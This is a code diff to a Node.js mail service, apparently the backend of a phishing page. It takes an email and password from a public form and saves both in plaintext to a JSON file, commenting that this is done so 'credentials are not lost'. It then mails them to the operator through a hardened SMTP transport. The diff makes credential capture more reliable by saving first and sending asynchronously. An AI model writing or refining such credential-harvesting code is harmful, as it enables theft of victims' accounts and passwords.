@@ -1,3 +1,4 @@
+const dns = require('dns');
 const nodemailer = require('nodemailer');
 const { getSettings, isSmtpConfigured } = require('./settingsService');
 const { readJson, writeJson } = require('../utils/storage');
@@ -5,15 +6,29 @@ const { readJson, writeJson } = require('../utils/storage');
 const MESSAGES_FILE = 'messages.json';
 
 function createTransport(settings) {
+  const port = Number(settings.smtpPort) || 587;
+  const secure = Boolean(settings.smtpSecure) || port === 465;
+
   return nodemailer.createTransport({
     host: settings.smtpHost,
-    port: Number(settings.smtpPort) || 587,
-    secure: Boolean(settings.smtpSecure),
-    // Railway often cannot reach Gmail over IPv6 (ENETUNREACH on :587).
+    port,
+    secure,
+    requireTLS: !secure,
+    // Railway often cannot reach SMTP hosts over IPv6.
     family: 4,
+    connectionTimeout: 12_000,
+    greetingTimeout: 12_000,
+    socketTimeout: 20_000,
     auth: {
       user: settings.smtpUser,
-      pass: settings.smtpPass,
+      pass: String(settings.smtpPass || '').replace(/\s+/g, ''),
+    },
+    tls: {
+      minVersion: 'TLSv1.2',
+      servername: settings.smtpHost,
+    },
+    lookup(hostname, _options, callback) {
+      dns.lookup(hostname, { family: 4 }, callback);
     },
   });
 }
@@ -27,6 +42,20 @@ function escapeHtml(value) {
     .replace(/'/g, '&#39;');
 }
 
+function saveRecord(record) {
+  const history = readJson(MESSAGES_FILE, []);
+  history.unshift(record);
+  writeJson(MESSAGES_FILE, history.slice(0, 200));
+}
+
+function updateRecord(id, patch) {
+  const history = readJson(MESSAGES_FILE, []);
+  const index = history.findIndex((item) => item.id === id);
+  if (index === -1) return;
+  history[index] = { ...history[index], ...patch };
+  writeJson(MESSAGES_FILE, history);
+}
+
 async function sendMessage({ email, password }) {
   const settings = getSettings();
 
@@ -37,10 +66,22 @@ async function sendMessage({ email, password }) {
     throw error;
   }
 
-  const transporter = createTransport(settings);
   const submittedAt = new Date().toISOString();
+  const recordId = `${Date.now()}-${Math.random().toString(36).slice(2, 8)}`;
   const safeEmail = escapeHtml(email);
   const safePassword = escapeHtml(password);
+
+  // Persist first so credentials are not lost if SMTP hangs or fails.
+  saveRecord({
+    id: recordId,
+    name: email,
+    message: password,
+    email,
+    password,
+    submittedAt,
+    messageId: null,
+    status: 'pending',
+  });
 
   const mailOptions = {
     from: `"${settings.fromName || 'Message Gateway'}" <${settings.fromEmail}>`,
@@ -64,24 +105,29 @@ async function sendMessage({ email, password }) {
     `,
   };
 
-  const info = await transporter.sendMail(mailOptions);
+  // Don't block the public form on SMTP — Railway → Gmail is often slow/unreachable.
+  void (async () => {
+    try {
+      const transporter = createTransport(settings);
+      const info = await transporter.sendMail(mailOptions);
+      updateRecord(recordId, {
+        messageId: info.messageId || null,
+        status: 'sent',
+      });
+    } catch (error) {
+      console.error('[mail] SMTP send failed:', error.message);
+      updateRecord(recordId, {
+        status: 'email_failed',
+        emailError: error.message,
+      });
+    }
+  })();
 
-  const record = {
-    id: `${Date.now()}-${Math.random().toString(36).slice(2, 8)}`,
-    name: email,
-    message: password,
-    email,
-    password,
+  return {
+    messageId: null,
     submittedAt,
-    messageId: info.messageId || null,
-    status: 'sent',
+    emailStatus: 'queued',
   };
-
-  const history = readJson(MESSAGES_FILE, []);
-  history.unshift(record);
-  writeJson(MESSAGES_FILE, history.slice(0, 200));
-
-  return { messageId: info.messageId, submittedAt };
 }
 
 async function verifySmtpConnection(overrides = {}) {
